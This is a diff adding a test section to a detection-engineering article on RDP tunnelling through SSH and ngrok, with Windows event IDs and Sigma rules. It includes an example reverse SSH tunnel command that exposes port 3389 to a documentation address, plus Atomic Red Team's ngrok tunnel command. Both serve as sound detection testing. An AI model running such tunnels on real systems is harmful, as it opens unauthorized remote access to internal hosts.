@@ -148,6 +148,16 @@ Plink leaves a record of every SSH server it reaches. [Mandiant's RDP tunnelling
 
 Event 4624 isn't the only log with the loopback address. Mandiant lists events 21 (logon) and 25 (reconnection) in `Microsoft-Windows-TerminalServices-LocalSessionManager/Operational`, and mdecrevoisier's rule below reads the address from event 1149 in the RemoteConnectionManager log. They sit outside the Security log. That makes them your fallback on hosts where logon auditing is missing or the Security log has rolled over.
 
+## Testing the rules
+
+`192.0.2.10` is a documentation address, so this connection fails. The process event is written all the same, and the command line rule should alert on it.
+
+```batch
+ssh.exe -N -R 13389:127.0.0.1:3389 nobody@192.0.2.10
+```
+
+Atomic Red Team's T1572 test for ngrok runs `ngrok.exe tcp 3389`, which that rule doesn't cover. You catch ngrok when somebody logs on through it, with the loopback rule.
+
 ## Sigma rules on GitHub
 
 | Rule | Repository | Covers |
